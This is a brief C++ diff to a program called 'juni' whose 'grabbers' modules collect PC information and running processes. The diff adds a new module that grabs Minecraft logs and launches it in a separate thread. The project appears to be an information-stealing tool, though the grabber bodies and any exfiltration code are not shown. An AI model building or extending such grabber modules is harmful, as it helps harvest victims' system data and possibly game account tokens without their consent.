@@ -5,6 +5,7 @@
 #include "utils.h"
 #include "grabbers/getpcinfo.h"
 #include "grabbers/getprocesses.h"
+#include "grabbers/minecraft.h"
 
 #include <iostream>
 #include <Windows.h>
@@ -25,10 +26,11 @@ namespace juni {
 		fs::path full = exePath.parent_path() / exePath.filename();
 
 		Debug::LogWarn("Executable path (This isnt a warning, just getting your attention): " + full.string());
-		Debug::Log("Juni initialized");
+		Debug::Log("Juni initialized, now executing modules.");
 
-		std::jthread pinf(grab::GetPCInfo);
+		std::jthread pinfo(grab::GetPCInfo);
 		std::jthread pproc(grab::GetProcesses);
+		std::jthread gmlog(grab::getMinecraftLogs);
 	}
 
 	void sendTestMsg() {
